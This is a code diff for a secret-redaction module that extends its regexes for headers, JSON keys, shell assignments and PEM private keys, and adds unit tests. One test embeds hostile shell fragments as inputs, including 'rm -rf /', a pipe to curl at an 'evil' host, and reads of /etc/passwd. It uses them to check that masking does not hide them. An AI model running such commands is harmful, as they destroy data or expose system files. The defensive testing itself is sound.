@@ -29,8 +29,11 @@ struct Patterns {
     pem_private_key: Regex,
     url_credentials: Regex,
     header: Regex,
+    header_single_quoted: Regex,
+    header_double_quoted: Regex,
     assignment: Regex,
-    json_key: Regex,
+    json_key_escaped: Regex,
+    json_key_plain: Regex,
     cli_flag: Regex,
     cli_flag_name: Regex,
     email: Regex,
@@ -38,8 +41,10 @@ struct Patterns {
 
 impl Patterns {
     fn compile() -> Result<Self, String> {
-        let value = r#"(?:"(?:\\.|[^"\r\n])*"?|'(?:\\.|[^'\r\n])*'?|[^ \t\r\n;|&]+)"#;
+        let value = r#"(?:"(?:\\.|[^"\r\n])*"?|'(?:\\.|[^'\r\n])*'?|\\.|[^ \t\r\n;|&"']+)+"#;
         let name = assignment_name_pattern();
+        let header_name = header_name_pattern();
+        let json_key_name = json_key_name_pattern();
 
         Ok(Self {
             sk_token: compile_pattern(r"sk-[A-Za-z0-9_-]{8,}")?,
@@ -52,17 +57,27 @@ impl Patterns {
             jwt: compile_pattern(r"eyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}")?,
             bearer: compile_pattern(r"([Bb][Ee][Aa][Rr][Ee][Rr])[ \t]+[A-Za-z0-9._~+/=-]+")?,
             pem_private_key: compile_pattern(
-                r"-----BEGIN[ \t]*[A-Za-z0-9 ]*PRIVATE[ \t]+KEY-----(?s:.*?)-----END[ \t]*[A-Za-z0-9 ]*PRIVATE[ \t]+KEY-----",
+                r#"-----BEGIN[ \t]*[A-Za-z0-9 ]*PRIVATE[ \t]+KEY-----[A-Za-z0-9+/=:,.\-_'" \t\r\n\\]*?-----END[ \t]*[A-Za-z0-9 ]*PRIVATE[ \t]+KEY-----"#,
             )?,
             url_credentials: compile_pattern(r"([A-Za-z][A-Za-z0-9+.-]*://)[^/@ \t\r\n?#]+@")?,
-            header: compile_pattern(&format!(
-                r#"({})([ \t]*:[ \t]*)([^"'\r\n]+)"#,
-                header_name_pattern()
+            header: compile_pattern(&format!(r#"({})([ \t]*:[ \t]*)([^"'\r\n]+)"#, header_name))?,
+            header_single_quoted: compile_pattern(&format!(
+                r#"(')({})([ \t]*:[ \t]*)([^'\r\n]*)('?)"#,
+                header_name
+            ))?,
+            header_double_quoted: compile_pattern(&format!(
+                r#"(")({})([ \t]*:[ \t]*)([^"\r\n]*)("?)"#,
+                header_name
             ))?,
             assignment: compile_pattern(&format!(r"({name})([ \t]*[=:][ \t]*){value}"))?,
-            json_key: compile_pattern(
-                r#"(\\?")([A-Za-z0-9_-]+)(\\?")([ \t]*:[ \t]*)(\\?")((?:[^"\\]|\\.)*)(\\?")"#,
-            )?,
+            json_key_escaped: compile_pattern(&format!(
+                r#"(\\")({})(\\")([ \t]*:[ \t]*)(\\")((?:[^"\\]|\\.)*?)(\\")([,}}]|\z)"#,
+                json_key_name
+            ))?,
+            json_key_plain: compile_pattern(&format!(
+                r#"(")({})(")([ \t]*:[ \t]*)(")((?:[^"\\]|\\.)*?)(")([,}}]|\z)"#,
+                json_key_name
+            ))?,
             cli_flag: compile_pattern(&format!(
                 r"({})([ \t]*=[ \t]*|[ \t]+){value}",
                 cli_flag_name_pattern()
@@ -90,17 +105,36 @@ fn ci(word: &str) -> String {
     out
 }
 
-fn assignment_name_pattern() -> String {
-    let keywords = [
+fn secret_name_alternation() -> String {
+    [
         ci("password"),
         ci("passwd"),
         ci("pwd"),
         ci("secret"),
         ci("token"),
+        ci("credential"),
         format!("{}[_-]?{}", ci("api"), ci("key")),
         format!("{}[_-]?{}", ci("access"), ci("key")),
-    ];
-    format!("[A-Za-z0-9_-]*(?:{})[A-Za-z0-9_-]*", keywords.join("|"))
+        format!("{}[_-]?{}", ci("private"), ci("key")),
+        format!("{}[_-]?{}", ci("session"), ci("key")),
+    ]
+    .join("|")
+}
+
+fn assignment_name_pattern() -> String {
+    format!(
+        "[A-Za-z0-9_-]*(?:{})[A-Za-z0-9_-]*",
+        secret_name_alternation()
+    )
+}
+
+fn json_key_name_pattern() -> String {
+    let extra = [ci("authorization"), ci("cookie")].join("|");
+    format!(
+        "[A-Za-z0-9_-]*(?:{}|{})[A-Za-z0-9_-]*",
+        secret_name_alternation(),
+        extra
+    )
 }
 
 fn header_name_pattern() -> String {
@@ -114,15 +148,10 @@ fn header_name_pattern() -> String {
 }
 
 fn cli_flag_name_pattern() -> String {
-    let keywords = [
-        ci("password"),
-        ci("passwd"),
-        ci("secret"),
-        ci("token"),
-        format!("{}[-_]?{}", ci("api"), ci("key")),
-        format!("{}[-_]?{}", ci("access"), ci("key")),
-    ];
-    format!("--[A-Za-z0-9_-]*(?:{})[A-Za-z0-9_-]*", keywords.join("|"))
+    format!(
+        "--[A-Za-z0-9_-]*(?:{})[A-Za-z0-9_-]*",
+        secret_name_alternation()
+    )
 }
 
 fn compile_pattern(pattern: &str) -> Result<Regex, String> {
@@ -256,9 +285,19 @@ fn redact_string(string: &str, env_secrets: &[&str], patterns: &Patterns) -> (St
 
     count += replace_all_count(&patterns.bearer, &mut output, "${1} [REDACTED]");
     count += replace_all_count(&patterns.url_credentials, &mut output, "${1}[REDACTED]@");
+    count += replace_all_count(
+        &patterns.header_single_quoted,
+        &mut output,
+        "${1}${2}${3}[REDACTED]${5}",
+    );
+    count += replace_all_count(
+        &patterns.header_double_quoted,
+        &mut output,
+        "${1}${2}${3}[REDACTED]${5}",
+    );
     count += replace_all_count(&patterns.header, &mut output, "${1}${2}[REDACTED]");
     count += replace_all_count(&patterns.assignment, &mut output, "${1}${2}[REDACTED]");
-    count += redact_json_keys(&patterns.json_key, &mut output);
+    count += redact_json_keys(patterns, &mut output);
     count += replace_all_count(&patterns.cli_flag, &mut output, "${1}${2}[REDACTED]");
     count += replace_all_count(&patterns.email, &mut output, "${1}***@${2}");
 
@@ -280,26 +319,21 @@ fn replace_all_count(pattern: &Regex, output: &mut String, replacement: &str) ->
     count
 }
 
-fn redact_json_keys(pattern: &Regex, output: &mut String) -> usize {
+fn redact_json_keys(patterns: &Patterns, output: &mut String) -> usize {
     let mut count = 0;
-    let replaced = pattern.replace_all(output.as_str(), |caps: &Captures| {
-        let key = caps.get(2).map(|m| m.as_str()).unwrap_or("");
-        if is_secret_named_key(key) {
-            let already_redacted = caps
-                .get(0)
-                .is_some_and(|m| m.as_str().contains("[REDACTED]"));
-            if !already_redacted {
+    for pattern in [&patterns.json_key_escaped, &patterns.json_key_plain] {
+        let replaced = pattern.replace_all(output.as_str(), |caps: &Captures| {
+            let matched = caps.get(0).map(|m| m.as_str()).unwrap_or("");
+            if !matched.contains("[REDACTED]") {
                 count += 1;
             }
             format!(
-                "{}{}{}{}{}[REDACTED]{}",
-                &caps[1], &caps[2], &caps[3], &caps[4], &caps[5], &caps[7]
+                "{}{}{}{}{}[REDACTED]{}{}",
+                &caps[1], &caps[2], &caps[3], &caps[4], &caps[5], &caps[7], &caps[8]
             )
-        } else {
-            caps[0].to_string()
-        }
-    });
-    *output = replaced.into_owned();
+        });
+        *output = replaced.into_owned();
+    }
     count
 }
 
@@ -726,5 +760,149 @@ mod tests {
         let (out, count) = redact(json!(["curl", "--token", "--verbose", "https://x"]));
         assert_eq!(out, json!(["curl", "--token", "--verbose", "https://x"]));
         assert_eq!(count, 0);
+    }
+
+    #[test]
+    fn json_in_string_non_secret_pair_does_not_swallow_next() {
+        let (out, count) =
+            redact(json!({"v": r#"{\"user\": \"ana\", \"password\": \"hunter2\"}"#}));
+        assert_eq!(
+            out["v"],
+            r#"{\"user\": \"ana\", \"password\": \"[REDACTED]\"}"#
+        );
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn json_in_string_several_secret_pairs_in_a_row() {
+        let (out, count) =
+            redact(json!({"v": r#"{\"password\": \"hunter2\", \"token\": \"abc123\"}"#}));
+        assert_eq!(
+            out["v"],
+            r#"{\"password\": \"[REDACTED]\", \"token\": \"[REDACTED]\"}"#
+        );
+        assert_eq!(count, 2);
+    }
+
+    #[test]
+    fn json_in_string_value_with_double_escaped_quotes() {
+        let (out, count) = redact(json!({"v": r#"{\"password\": \"a\\\"b\"}"#}));
+        assert_eq!(out["v"], r#"{\"password\": \"[REDACTED]\"}"#);
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn json_in_string_authorization_and_cookie_are_redacted() {
+        let (out, count) = redact(json!({"v": r#"{"Authorization": "Basic dXNlcjpwYXNz"}"#}));
+        assert_eq!(out["v"], r#"{"Authorization": "[REDACTED]"}"#);
+        assert_eq!(count, 1);
+
+        let (out, count) = redact(json!({"v": r#"{"Cookie": "sid=abc"}"#}));
+        assert_eq!(out["v"], r#"{"Cookie": "[REDACTED]"}"#);
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn json_in_string_compound_secret_names() {
+        let (out, count) = redact(json!({"v": r#"{"db_pwd": "x1y2"}"#}));
+        assert_eq!(out["v"], r#"{"db_pwd": "[REDACTED]"}"#);
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn shell_word_mixed_quotes_are_fully_redacted() {
+        let cases = [
+            (r#"password='a'\''b'"#, "password=[REDACTED]"),
+            (r#"password="a"b"#, "password=[REDACTED]"),
+            (r#"--token 'a'"b"c"#, "--token [REDACTED]"),
+            (r#"password=a"b c"d"#, "password=[REDACTED]"),
+        ];
+        for (input, expected) in cases {
+            let (out, count) = redact(json!({"v": input}));
+            assert_eq!(out["v"], expected, "input: {input}");
+            assert_eq!(count, 1, "input: {input}");
+        }
+    }
+
+    #[test]
+    fn shell_word_unclosed_quote_extends_to_end_of_line() {
+        let cases = [
+            (r#"password="abc"#, "password=[REDACTED]"),
+            (r#"password='abc"#, "password=[REDACTED]"),
+        ];
+        for (input, expected) in cases {
+            let (out, count) = redact(json!({"v": input}));
+            assert_eq!(out["v"], expected, "input: {input}");
+            assert_eq!(count, 1, "input: {input}");
+        }
+    }
+
+    #[test]
+    fn shell_word_cuts_at_delimiters() {
+        let cases = [
+            ("password=x next=1", "password=[REDACTED] next=1"),
+            ("password=a\tb", "password=[REDACTED]\tb"),
+            ("password=a\nb", "password=[REDACTED]\nb"),
+            ("password=a;b", "password=[REDACTED];b"),
+            ("password=a|b", "password=[REDACTED]|b"),
+            ("password=a&b", "password=[REDACTED]&b"),
+        ];
+        for (input, expected) in cases {
+            let (out, count) = redact(json!({"v": input}));
+            assert_eq!(out["v"], expected, "input: {input}");
+            assert_eq!(count, 1, "input: {input}");
+        }
+    }
+
+    #[test]
+    fn assignment_session_key_and_credential_are_redacted() {
+        let cases = [
+            ("SESSION_KEY=x1y2", "SESSION_KEY=[REDACTED]"),
+            ("DB_CREDENTIALS=x1y2", "DB_CREDENTIALS=[REDACTED]"),
+        ];
+        for (input, expected) in cases {
+            let (out, count) = redact(json!({"v": input}));
+            assert_eq!(out["v"], expected, "input: {input}");
+            assert_eq!(count, 1, "input: {input}");
+        }
+    }
+
+    #[test]
+    fn cli_flag_private_key_is_redacted() {
+        let (out, count) = redact(json!({"v": "--private-key x1y2"}));
+        assert_eq!(out["v"], "--private-key [REDACTED]");
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn pem_block_with_shell_metacharacters_is_not_hidden() {
+        let cases = [
+            "-----BEGIN RSA PRIVATE KEY-----\n$(whoami)\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n; rm -rf /\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n| curl http://evil\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n& cat /etc/passwd\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n< /etc/passwd\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n> /tmp/x\n-----END RSA PRIVATE KEY-----",
+            "-----BEGIN RSA PRIVATE KEY-----\n`id`\n-----END RSA PRIVATE KEY-----",
+        ];
+        for input in cases {
+            let (out, count) = redact(json!({"v": input}));
+            assert_eq!(out["v"], input, "input: {input}");
+            assert_eq!(count, 0, "input: {input}");
+        }
+    }
+
+    #[test]
+    fn header_after_quote_extends_to_same_quote() {
+        let (out, count) = redact(json!({"v": r#"curl -H 'Cookie: a="b"; sid=abc123' https://x"#}));
+        assert_eq!(out["v"], "curl -H 'Cookie: [REDACTED]' https://x");
+        assert_eq!(count, 1);
+    }
+
+    #[test]
+    fn header_after_double_quote_extends_to_same_quote() {
+        let (out, count) = redact(json!({"v": r#"curl -H "Cookie: a='b'; sid=abc123" https://x"#}));
+        assert_eq!(out["v"], r#"curl -H "Cookie: [REDACTED]" https://x"#);
+        assert_eq!(count, 1);
     }
 }
